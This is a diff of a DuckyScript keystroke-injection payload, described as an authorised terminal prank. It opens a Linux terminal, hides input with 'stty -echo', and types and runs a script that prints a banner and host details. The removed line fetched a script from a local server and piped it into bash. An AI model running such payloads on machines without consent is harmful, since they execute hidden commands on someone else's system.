@@ -1,11 +1,51 @@
 REM DarkSecLabz terminal prank (Linux)
-REM Uses the Cardputer's local cinder.local server over IPv4.
+REM Offline: writes and runs a local script with hidden commands.
 REM Authorized use only. Harmless visual prank.
 DELAY 1000
 CTRL ALT t
 DELAY 1500
-STRING clear; stty -echo
+STRING clear; printf '\033[1;36m[*] establishing secure channel...\033[0m\n'; stty -echo
 ENTER
-DELAY 300
-STRING command -v curl>/dev/null&&curl -4 --noproxy '*' -fsSL --retry 2 --http1.1 http://cinder.local:8081/darkseclabz.sh|bash;stty echo</dev/tty
+DELAY 200
+STRING : > /tmp/darksec.sh
+ENTER
+STRING printf '%s\n' clear >> /tmp/darksec.sh
+ENTER
+STRING printf '%s\n' 'printf '"'"'\033[?25l'"'"'' >> /tmp/darksec.sh
+ENTER
+STRING printf '%s\n' 'printf '"'"'\033[1;35m=====================================================\033[0m\n'"'"'' >> /tmp/darksec.sh
+ENTER
+STRING printf '%s\n' 'printf '"'"'\033[1;36m'"'"'' >> /tmp/darksec.sh
+ENTER
+STRING printf '%s\n' 'if command -v figlet >/dev/null 2>&1; then figlet -f slant DARKSECLABZ; else printf '"'"'%s\n'"'"' '"'"'  D A R K S E C L A B Z'"'"'; fi' >> /tmp/darksec.sh
+ENTER
+STRING printf '%s\n' 'printf '"'"'\033[0m'"'"'' >> /tmp/darksec.sh
+ENTER
+STRING printf '%s\n' 'printf '"'"'\033[1;35m=====================================================\033[0m\n'"'"'' >> /tmp/darksec.sh
+ENTER
+STRING printf '%s\n' 'printf '"'"'\033[1;5;33m        W E L C O M E   T O   D A R K S E C L A B Z        \033[0m'"'"'; sleep 0.25' >> /tmp/darksec.sh
+ENTER
+STRING printf '%s\n' 'printf '"'"'\r\033[2K\033[1;5;35m        W E L C O M E   T O   D A R K S E C L A B Z        \033[0m'"'"'; sleep 0.25' >> /tmp/darksec.sh
+ENTER
+STRING printf '%s\n' 'printf '"'"'\r\033[2K\033[1;5;33m        W E L C O M E   T O   D A R K S E C L A B Z        \033[0m\n'"'"'' >> /tmp/darksec.sh
+ENTER
+STRING printf '%s\n' 'printf '"'"'\033[1;31m[!]\033[0m authorized access only\n'"'"'' >> /tmp/darksec.sh
+ENTER
+STRING printf '%s\n' 'printf '"'"'\033[1;36m[*]\033[0m loading dark modules'"'"'; sleep 0.25' >> /tmp/darksec.sh
+ENTER
+STRING printf '%s\n' 'printf '"'"' .'"'"'; sleep 0.25; printf '"'"' .'"'"'; sleep 0.25; printf '"'"' .\n'"'"'' >> /tmp/darksec.sh
+ENTER
+STRING printf '%s\n' 'printf '"'"'\033[1;32m[+]\033[0m host   : %s\n'"'"' "$(hostname)"' >> /tmp/darksec.sh
+ENTER
+STRING printf '%s\n' 'printf '"'"'\033[1;32m[+]\033[0m user   : %s\n'"'"' "$(whoami)"' >> /tmp/darksec.sh
+ENTER
+STRING printf '%s\n' 'printf '"'"'\033[1;32m[+]\033[0m kernel : %s\n'"'"' "$(uname -sr)"' >> /tmp/darksec.sh
+ENTER
+STRING printf '%s\n' 'printf '"'"'\033[1;32m[+]\033[0m time   : %s\n'"'"' "$(date)"' >> /tmp/darksec.sh
+ENTER
+STRING printf '%s\n' 'printf '"'"'\033[1;5;35m           D A R K S E C L A B Z   O N L I N E           \033[0m\n'"'"'' >> /tmp/darksec.sh
+ENTER
+STRING printf '%s\n' 'printf '"'"'\033[?25h'"'"'' >> /tmp/darksec.sh
+ENTER
+STRING bash /tmp/darksec.sh; rm -f /tmp/darksec.sh; stty echo </dev/tty
 ENTER
